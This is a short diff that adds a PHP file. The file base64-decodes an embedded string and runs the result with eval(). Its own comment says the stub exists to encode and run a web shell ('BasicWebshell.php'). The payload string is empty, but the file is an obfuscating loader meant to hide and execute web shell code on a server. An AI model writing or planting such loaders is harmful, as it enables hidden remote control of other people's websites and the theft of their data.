@@ -1,0 +1,4 @@
+<?php
+	$contents = base64_decode(""); //If you want to encode BasicWebshell.php and run it like this
+	eval("?>" . $contents);
+?>
